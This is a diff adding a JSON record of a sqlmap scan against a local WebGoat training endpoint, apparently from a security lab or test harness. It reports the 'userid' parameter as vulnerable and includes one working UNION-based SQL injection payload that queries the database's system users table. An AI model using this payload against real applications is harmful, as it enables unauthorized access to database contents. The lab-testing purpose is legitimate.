@@ -1,0 +1,16 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:8080/WebGoat/SqlInjection/assignment5b",
+  "param": "userid",
+  "method": "POST",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 1,
+  "risk": 1,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 29 HTTP(s) requests:",
+  "payloads": [
+    "Type: UNION query",
+    "Payload: login_count=1&userid=1 UNION ALL SELECT NULL,NULL,CHAR(113)||CHAR(98)||CHAR(98)||CHAR(118)||CHAR(113)||CHAR(66)||CHAR(72)||CHAR(70)||CHAR(73)||CHAR(117)||CHAR(66)||CHAR(102)||CHAR(72)||CHAR(85)||CHAR(77)||CHAR(69)||CHAR(79)||CHAR(76)||CHAR(109)||CHAR(67)||CHAR(105)||CHAR(68)||CHAR(70)||CHAR(88)||CHAR(110)||CHAR(104)||CHAR(98)||CHAR(73)||CHAR(101)||CHAR(69)||CHAR(90)||CHAR(107)||CHAR(84)||CHAR(75)||CHAR(99)||CHAR(84)||CHAR(99)||CHAR(82)||CHAR(70)||CHAR(107)||CHAR(100)||CHAR(118)||CHAR(121)||CHAR(67)||CHAR(119)||CHAR(113)||CHAR(120)||CHAR(98)||CHAR(98)||CHAR(113),NULL,NULL,NULL,NULL FROM INFORMATION_SCHEMA.SYSTEM_USERS-- iLQD"
+  ]
+}
